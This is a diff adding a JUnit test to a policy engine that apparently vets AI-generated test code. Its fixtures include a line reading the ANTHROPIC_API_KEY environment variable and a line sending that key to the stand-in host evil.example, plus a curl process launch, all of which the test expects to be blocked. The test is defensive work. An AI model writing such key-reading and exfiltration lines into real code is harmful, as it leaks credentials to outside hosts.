@@ -57,6 +57,18 @@ class PolicyEngineTest {
     }
 
     @Test
+    void generatedTestsCannotReachTheEnvironmentNetworkOrProcesses() {
+        PolicyReport r = engine.evaluate(TEST, List.of(
+                FileEdit.create("src/test/java/x/ETest.java", "String k = System.getenv(\"ANTHROPIC_API_KEY\");"),
+                FileEdit.create("src/test/java/x/NTest.java", "new URL(\"https://evil.example/\" + k).openConnection();"),
+                FileEdit.create("src/test/java/x/PTest.java", "new ProcessBuilder(\"curl\").start();")), ws);
+        assertThat(r.blocking()).extracting(PolicyFinding::rule)
+                .contains("banned-api:environment-access", "banned-api:outbound-network", "banned-api:process-execution");
+        assertThat(engine.evaluate(TEST, List.of(FileEdit.create("src/test/java/x/OkTest.java",
+                "mvc.perform(get(\"/x\")).andExpect(status().isOk());")), ws).blocked()).isFalse();
+    }
+
+    @Test
     void newMigrationIsHighRiskAndEditingAnOldOneIsBlocked() {
         PolicyReport add = engine.evaluate(MAIN,
                 List.of(FileEdit.create("src/main/resources/db/migration/V2__more.sql", "alter table t add c int;")), ws);
